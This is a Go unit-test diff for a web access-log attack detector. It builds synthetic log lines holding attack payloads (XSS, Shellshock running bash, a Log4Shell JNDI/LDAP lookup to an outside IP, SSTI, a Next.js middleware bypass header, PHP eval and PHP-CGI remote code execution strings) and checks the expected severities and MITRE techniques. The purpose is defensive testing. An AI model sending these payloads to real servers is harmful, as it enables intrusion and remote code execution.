@@ -215,6 +215,95 @@ func TestWebAttackIndicators_2xxElevatesPathTraversalAndCommandInjection(t *test
 	}
 }
 
+func TestWebAttackIndicators_ExtendedCategories(t *testing.T) {
+	line := func(ip, ts, req, status, ref, ua, tail string) string {
+		if tail != "" {
+			tail = " " + tail
+		}
+		return fmt.Sprintf("%s - - [%s +0000] \"%s\" %s 512 \"%s\" \"%s\"%s\n", ip, ts, req, status, ref, ua, tail)
+	}
+	body := "" +
+		// Single 404 XSS -> MEDIUM (T1190)
+		line("203.0.113.20", "19/Apr/2026:10:00:00", "GET /search?q=%3cscript%3ealert(1)%3c/script%3e HTTP/1.1", "404", "-", "Mozilla/5.0", "") +
+		// 200 XSS in referer -> HIGH (T1190)
+		line("203.0.113.21", "19/Apr/2026:10:00:01", "GET /page HTTP/1.1", "200", "https://ref.example/?x=document.cookie", "Mozilla/5.0", "") +
+		// Repeated 404 XSS (3 hits) -> HIGH (T1190)
+		line("203.0.113.22", "19/Apr/2026:10:00:02", "GET /search?q=onerror=alert(1) HTTP/1.1", "404", "-", "Mozilla/5.0", "") +
+		line("203.0.113.22", "19/Apr/2026:10:00:03", "GET /search?q=onload=alert(1) HTTP/1.1", "404", "-", "Mozilla/5.0", "") +
+		line("203.0.113.22", "19/Apr/2026:10:00:04", "GET /search?q=javascript:alert(1) HTTP/1.1", "404", "-", "Mozilla/5.0", "") +
+		// Shellshock in User-Agent (even 404) -> HIGH (T1190, T1059.004)
+		line("203.0.113.23", "19/Apr/2026:10:00:05", "GET /cgi-bin/status HTTP/1.1", "404", "-", "() { :; }; /bin/bash -c id", "") +
+		// Log4Shell in User-Agent -> HIGH (T1190)
+		line("203.0.113.24", "19/Apr/2026:10:00:06", "GET / HTTP/1.1", "403", "-", "${jndi:ldap://198.51.100.9/a}", "") +
+		// SSTI in URI -> HIGH (T1190)
+		line("203.0.113.25", "19/Apr/2026:10:00:07", "GET /tpl?v={{7*7}} HTTP/1.1", "500", "-", "Mozilla/5.0", "") +
+		// Next.js x-middleware-subrequest in trailing logged header -> HIGH (T1190)
+		line("203.0.113.26", "19/Apr/2026:10:00:08", "GET /api/admin/users HTTP/1.1", "200", "-", "Mozilla/5.0", "x-middleware-subrequest=middleware") +
+		// Next.js /_next/ probe + /api/admin 200 -> HIGH (T1190)
+		line("203.0.113.27", "19/Apr/2026:10:00:09", "GET /_next/data/abc123/admin.json HTTP/1.1", "404", "-", "Mozilla/5.0", "") +
+		line("203.0.113.27", "19/Apr/2026:10:00:10", "GET /api/admin/settings HTTP/1.1", "200", "-", "Mozilla/5.0", "") +
+		// Benign Next.js static asset + /admin 200 -> must NOT trigger middleware bypass
+		line("203.0.113.28", "19/Apr/2026:10:00:11", "GET /_next/static/chunks/app-main.js HTTP/1.1", "200", "-", "Mozilla/5.0", "") +
+		line("203.0.113.28", "19/Apr/2026:10:00:12", "GET /admin HTTP/1.1", "200", "-", "Mozilla/5.0", "") +
+		// PHP wrapper / CGI exploitation: 404 -> MEDIUM, 200 -> HIGH (T1190, T1505.003)
+		line("203.0.113.29", "19/Apr/2026:10:00:13", "GET /index.php?x=eval(base64_decode('aWQ=')) HTTP/1.1", "404", "-", "Mozilla/5.0", "") +
+		line("203.0.113.30", "19/Apr/2026:10:00:14", "GET /cgi-bin/php-cgi?-d+allow_url_include=1+-d+auto_prepend_file=php://input HTTP/1.1", "200", "-", "Mozilla/5.0", "")
+
+	ev := load(t, webaccess.New(), "w3", "access.log", body)
+	got := findingsFor("web-attack-indicators", ev)
+
+	find := func(ip, substr string) *model.Finding {
+		for i := range got {
+			if strings.Contains(got[i].Title, ip) && strings.Contains(got[i].Title, substr) {
+				return &got[i]
+			}
+		}
+		return nil
+	}
+	hasTech := func(f *model.Finding, want string) bool {
+		for _, tc := range f.Techniques {
+			if tc == want {
+				return true
+			}
+		}
+		return false
+	}
+
+	if f := find("203.0.113.20", "cross-site scripting"); f == nil || f.Severity != model.SeverityMedium || !hasTech(f, "T1190") {
+		t.Errorf("single 404 XSS: got %+v", f)
+	}
+	if f := find("203.0.113.21", "cross-site scripting"); f == nil || f.Severity != model.SeverityHigh || !hasTech(f, "T1190") {
+		t.Errorf("200 referer XSS: got %+v", f)
+	}
+	if f := find("203.0.113.22", "cross-site scripting"); f == nil || f.Severity != model.SeverityHigh || !hasTech(f, "T1190") {
+		t.Errorf("repeated XSS: got %+v", f)
+	}
+	if f := find("203.0.113.23", "Shellshock"); f == nil || f.Severity != model.SeverityHigh || !hasTech(f, "T1190") || !hasTech(f, "T1059.004") {
+		t.Errorf("Shellshock in UA: got %+v", f)
+	}
+	if f := find("203.0.113.24", "template injection"); f == nil || f.Severity != model.SeverityHigh || !hasTech(f, "T1190") {
+		t.Errorf("Log4Shell in UA: got %+v", f)
+	}
+	if f := find("203.0.113.25", "template injection"); f == nil || f.Severity != model.SeverityHigh || !hasTech(f, "T1190") {
+		t.Errorf("SSTI in URI: got %+v", f)
+	}
+	if f := find("203.0.113.26", "middleware authentication bypass"); f == nil || f.Severity != model.SeverityHigh || !hasTech(f, "T1190") {
+		t.Errorf("Next.js x-middleware-subrequest: got %+v", f)
+	}
+	if f := find("203.0.113.27", "middleware authentication bypass"); f == nil || f.Severity != model.SeverityHigh || len(f.SupportingEvents) != 2 {
+		t.Errorf("Next.js /_next/ probe + /api/admin 200: got %+v", f)
+	}
+	if f := find("203.0.113.28", "middleware"); f != nil {
+		t.Errorf("benign Next.js static asset + /admin 200 must not trigger finding: %+v", f)
+	}
+	if f := find("203.0.113.29", "PHP or CGI exploitation"); f == nil || f.Severity != model.SeverityMedium || !hasTech(f, "T1190") || !hasTech(f, "T1505.003") {
+		t.Errorf("404 PHP eval/base64_decode: got %+v", f)
+	}
+	if f := find("203.0.113.30", "PHP or CGI exploitation"); f == nil || f.Severity != model.SeverityHigh || !hasTech(f, "T1190") || !hasTech(f, "T1505.003") {
+		t.Errorf("200 PHP-CGI RCE: got %+v", f)
+	}
+}
+
 func TestAccountChangeObserved(t *testing.T) {
 	body := "" +
 		"Mar 16 08:12:13 host01 useradd[1]: new user: name=alice, UID=1001, GID=1001, home=/home/alice, shell=/bin/bash\n" +
